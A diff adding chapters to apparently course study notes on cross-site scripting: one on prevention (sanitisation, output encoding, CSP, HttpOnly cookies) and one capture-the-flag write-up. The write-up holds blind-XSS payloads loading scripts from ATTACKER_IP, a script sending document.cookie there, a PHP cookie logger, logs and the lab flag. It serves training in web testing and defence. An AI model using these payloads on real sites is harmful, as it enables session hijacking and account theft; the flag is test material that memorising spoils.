@@ -30,6 +30,15 @@
 - Blind XSS Detection
 - Loading a Remote Script
 - Stealing the Session Cookie
+### 🛡️ Chapter 10: XSS Prevention
+- Front-end Protections
+- Back-end Protections
+- Server Configuration
+### 🏆 Chapter 11: Skill Assessment
+- Scenario
+- Reconnaissance
+- Blind XSS Field Identification
+- Cookie Exfiltration
 
 ---
 
@@ -508,7 +517,7 @@ The page is only visually altered once the injected JavaScript executes — if t
 ---
 
 <details>
-<summary><h2>🎣 Phishing</h2>
+<summary><h2>🎣 Phishing</h2></summary>
 
 Phishing attacks usually utilize legitimate-looking information to trick victims into sending their sensitive information to the attacker. A common form of XSS phishing attack is injecting fake login forms that send the login details to the attacker's server, which may then be used to log in on behalf of the victim and gain control over their account and sensitive information.
 
@@ -1092,6 +1101,314 @@ cat cookies.txt
 | Path | matching the application's path (e.g. `/hijacking`) |
 
 Refreshing the page after setting the cookie grants access as the victim.
+
+</details>
+
+</details>
+
+<details>
+<summary><h2>🛡️ XSS Prevention</h2></summary>
+
+XSS vulnerabilities revolve around two points in a web application: a **Source** (a user input field) and a **Sink** (where that input is displayed). Prevention focuses on securing both points, on the front-end and the back-end.
+
+<details>
+<summary><h3>Front-end Protections</h3></summary>
+
+**Input Validation** — reject malformed input before it is submitted, e.g. validating an email field with a Regex:
+
+```javascript
+function validateEmail(email) {
+    const re = /^(([^<>()[\]\\.,;:\s@\"]+(\.[^<>()[\]\\.,;:\s@\"]+)*)|(\".+\"))@((\[[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\])|(([a-zA-Z\-0-9]+\.)+[a-zA-Z]{2,}))$/;
+    return re.test($("#login input[name=email]").val());
+}
+```
+
+**Input Sanitization** — escape special characters out of user input using a library like [DOMPurify](https://github.com/cure53/DOMPurify):
+
+```html
+<script type="text/javascript" src="dist/purify.min.js"></script>
+```
+```javascript
+let clean = DOMPurify.sanitize(dirty);
+```
+
+**Never place raw user input inside:**
+
+| Context | Example |
+|---|---|
+| JavaScript code | `<script></script>` |
+| CSS style code | `<style></style>` |
+| Tag/attribute fields | `<div name='INPUT'></div>` |
+| HTML comments | `<!-- -->` |
+
+**Avoid raw-HTML-writing functions** when user input is involved:
+
+| DOM | jQuery |
+|---|---|
+| `DOM.innerHTML` | `html()` |
+| `DOM.outerHTML` | `parseHTML()` |
+| `document.write()` | `add()` |
+| `document.writeln()` | `append()` / `prepend()` |
+| `document.domain` | `after()` / `before()` |
+| | `insertAfter()` / `insertBefore()` |
+| | `replaceAll()` / `replaceWith()` |
+
+</details>
+
+<details>
+<summary><h3>Back-end Protections</h3></summary>
+
+Front-end validation alone is insufficient — it can be bypassed with a custom GET/POST request — so the back-end must repeat these checks.
+
+**Input Validation** (PHP example):
+
+```php
+if (filter_var($_GET['email'], FILTER_VALIDATE_EMAIL)) {
+    // do task
+} else {
+    // reject input - do not display it
+}
+```
+
+**Input Sanitization:**
+
+```php
+addslashes($_GET['email']);
+```
+
+```javascript
+import DOMPurify from 'dompurify';
+var clean = DOMPurify.sanitize(dirty);
+```
+
+**Output HTML Encoding** — encode special characters (e.g. `<` → `&lt;`) so user input can be displayed safely without executing as code:
+
+```php
+htmlentities($_GET['email']);
+```
+
+```javascript
+import encode from 'html-entities';
+encode('<'); // -> '&lt;'
+```
+
+</details>
+
+<details>
+<summary><h3>Server Configuration</h3></summary>
+
+| Measure | Purpose |
+|---|---|
+| HTTPS across the entire domain | Encrypts traffic end-to-end |
+| `X-Content-Type-Options: nosniff` | Prevents MIME-type sniffing |
+| `Content-Security-Policy: script-src 'self'` | Only allows locally hosted scripts |
+| `HttpOnly` cookie flag | Prevents JavaScript from reading cookies |
+| `Secure` cookie flag | Cookies only transported over HTTPS |
+
+A **Web Application Firewall (WAF)** adds automatic detection/rejection of injection attempts at the HTTP layer. Some frameworks (e.g. ASP.NET) also ship built-in XSS protections.
+
+> Even with all of the above in place, secure coding and configuration can still leave gaps — offensive testing (as practiced in Chapters 1–9) remains necessary to validate real-world resilience against XSS.
+
+</details>
+
+</details>
+
+<details>
+<summary><h2>🏆 Skill Assessment</h2></summary>
+
+A Web Application Penetration Testing engagement for a company's new Security Blog, tasked specifically with testing for XSS vulnerabilities.
+
+<details>
+<summary><h3>Scenario</h3></summary>
+
+<table width="100%">
+<tr><td> 🎯 <b>Target</b> </td></tr>
+<tr><td>
+
+```
+http://10.129.234.166/assessment/
+```
+
+</td></tr>
+</table>
+
+**Objective:** retrieve the value of the `flag` cookie.
+
+</details>
+
+<details>
+<summary><h3>Reconnaissance</h3></summary>
+
+Automated discovery (XSStrike) against the search parameter:
+
+```
+http://10.129.234.166/assessment/?s=hola
+```
+
+returned candidate payloads using `onmouseover` event handlers — but inspecting the reflection first showed it landed in **plain HTML text** inside a `<span>`:
+
+```html
+<h1 class="page-title">
+    Results for "<span class="page-description search-term">hola</span>"
+</h1>
+```
+
+Testing an HTML-breakout payload (`</span>"<script>alert(window.origin)</script>`) confirmed the back-end **HTML-encodes** all reflected output (`<` → `&lt;`, `"` → `&quot;`) in both the `<span>` and the search `<input value="">` — this entry point is **not exploitable**.
+
+Pivoting to the blog's **comment form** (`wp-comments-post.php`) revealed a key clue in the post text:
+
+> *"comments must be approved by an admin, so submitting them may take a few seconds."*
+
+This indicates a **Blind XSS** scenario — the sink is the admin's moderation panel, not directly visible to the tester.
+
+</details>
+
+<details>
+<summary><h3>Blind XSS Field Identification</h3></summary>
+
+Candidate fields on the comment form: `comment` (textarea), `author`, `email`, `url` (input `value=""` attributes).
+
+**Listener setup** on the attacker machine:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+mkdir /tmp/tmpserver/htb && cd /tmp/tmpserver/htb
+sudo php -S 0.0.0.0:8080
+```
+
+</td></tr>
+</table>
+
+**One payload per field**, each pointing at a distinct path so the PHP server log reveals exactly which field executed:
+
+```
+# comment (textarea -> reflected as plain text/HTML content)
+<script src=http://ATTACKER_IP:8080/comment></script>
+
+# author (input value="")
+"><script src=http://ATTACKER_IP:8080/author></script>
+
+# email (input value="") — field enforces email format, use a valid address
+email@email.com
+
+# url (input value="")
+"><script src=http://ATTACKER_IP:8080/url></script>
+```
+
+> **NOTE:** the `email` field validates format client-side, rejecting the payload — a valid-looking address was submitted there while keeping the payload in the remaining fields.
+
+After submitting the comment once with all fields populated, the PHP server log confirmed execution once the admin opened the moderation panel:
+
+```bash
+[Mon Dec  7 21:06:00 2026] 10.129.234.166:50518 Accepted
+[Mon Dec  7 21:06:00 2026] 10.129.234.166:50518 [404]: GET /url - No such file or directory
+[Mon Dec  7 21:06:00 2026] 10.129.234.166:50518 Closing
+```
+
+The `GET /url` hit (even as a 404) confirmed the **`url` field** is the vulnerable injection point.
+
+</details>
+
+<details>
+<summary><h3>Cookie Exfiltration</h3></summary>
+
+With the vulnerable field and syntax confirmed, the attack chain is identical to [Stealing the Session Cookie](#) in Chapter 9: a remote `script.js` exfiltrates `document.cookie` to an `index.php` logger.
+
+Save the exfil script on the attacker's machine, in the same directory the PHP server serves from:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+nano script.js
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript — script.js</b> </td></tr>
+<tr><td>
+
+```javascript
+new Image().src='http://ATTACKER_IP:8080/index.php?c='+document.cookie
+```
+
+</td></tr>
+</table>
+
+Save the cookie-logging script in the same directory:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+nano index.php
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🗄️ <b>PHP — index.php</b> </td></tr>
+<tr><td>
+
+```php
+<?php
+if (isset($_GET['c'])) {
+    $list = explode(";", $_GET['c']);
+    foreach ($list as $key => $value) {
+        $cookie = urldecode($value);
+        $file = fopen("cookies.txt", "a+");
+        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}\n");
+        fclose($file);
+    }
+}
+?>
+```
+
+</td></tr>
+</table>
+
+Final comment payload in the `url` field:
+
+```
+"><script src=http://ATTACKER_IP:8080/script.js></script>
+```
+
+Server log after the admin viewed the moderation panel:
+
+```bash
+[Mon Dec  7 21:14:41 2026] 10.129.234.166:50662 [200]: GET /script.js
+[Mon Dec  7 21:14:41 2026] 10.129.234.166:50664 [200]: GET /index.php?c=wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-2=1796696081; flag=HTB{cr055_5173_5cr1p71n6_n1nj4}
+```
+
+`cookies.txt`:
+
+```bash
+Victim IP: 10.129.234.166 | Cookie: wordpress_test_cookie=WP Cookie check
+Victim IP: 10.129.234.166 | Cookie:  wp-settings-time-2=1796696081
+Victim IP: 10.129.234.166 | Cookie:  flag=HTB{cr055_5173_5cr1p71n6_n1nj4}
+```
+
+**Flag:** `HTB{cr055_5173_5cr1p71n6_n1nj4}`
 
 </details>
 
